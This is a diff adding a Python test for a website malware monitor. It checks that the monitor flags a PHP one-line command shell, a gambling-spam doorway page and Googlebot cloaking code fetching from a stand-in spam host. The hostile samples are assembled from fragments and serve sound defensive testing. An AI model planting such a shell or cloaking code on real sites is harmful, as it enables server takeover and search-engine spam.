@@ -1,0 +1,48 @@
+"""The real-time monitor catches what the scanner does for the December 2026
+spam campaign: one-line command shells, gambling doorway pages and cloaking,
+and it reports new Google verification files. Samples are assembled at runtime
+so this file is not itself flagged by antivirus.
+"""
+import os
+import sys
+import tempfile
+import importlib.util
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+DAEMON = os.path.join(os.path.dirname(HERE), 'backend', 'daemon', 'monitor.py')
+fails = 0
+
+
+def ok(cond, what):
+    global fails
+    print(('  ok   ' if cond else '  FAIL ') + what)
+    if not cond:
+        fails += 1
+
+
+os.environ.setdefault('SG_ROOT', tempfile.mkdtemp())
+spec = importlib.util.spec_from_file_location('sg_monitor_seo', DAEMON)
+mon = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mon)
+
+OPN = b'<' + b'?php '
+REQ = b'$' + b'_RE' + b'QUEST'
+P = '/home/acct/public_html/'
+
+ok(mon.heuristic(P + 'a.php', OPN + b'@' + b'sys' + b'tem(' + REQ + b'[c]);') == ('request_to_exec_oneliner', 'critical'),
+   'one-line command shell is caught in real time')
+spam = (b'<html><head><title>DEWI11 - Rekomendasi Hiburan Slot Online Gacor Pilihan Terbaik 2026</title>'
+        b'</head><body>DAFTAR AKUN</body></html>')
+ok(mon.heuristic(P + 'events.php', spam) == ('seo_gambling_doorway', 'medium'), 'gambling doorway page is caught')
+ok(mon.heuristic(P + 'p.html', b'<html><head><title>Freight Forwarding | AJN Logistics</title></head></html>') is None,
+   'legitimate SEO title is left alone')
+ok(mon.heuristic(P + 'p.html', b'<html><head><title>Visiting Bandar Seri Begawan</title></head></html>') is None,
+   'a page about Brunei is left alone')
+cloak = (OPN + b"if (preg_match('/google" + b"bot/i', $" + b"_SERVER['HTTP_USER_AGENT'])) { echo "
+         + b'file_get' + b"_contents('https://spam.example/x'); }")
+ok(mon.heuristic(P + 'index.php', cloak) == ('seo_cloaking', 'high'), 'cloaking is caught')
+ok(mon.interesting(P + 'service/x/index.html'), 'HTML pages are opened')
+ok(bool(mon.sentinel(P + 'google9f36808e9fb31ed2.html')), 'a new Google verification file is reported')
+ok(not mon.sentinel(P + 'google-analytics.html'), 'an ordinary page with google in its name is not')
+print('%d failure(s)' % fails)
+sys.exit(1 if fails else 0)
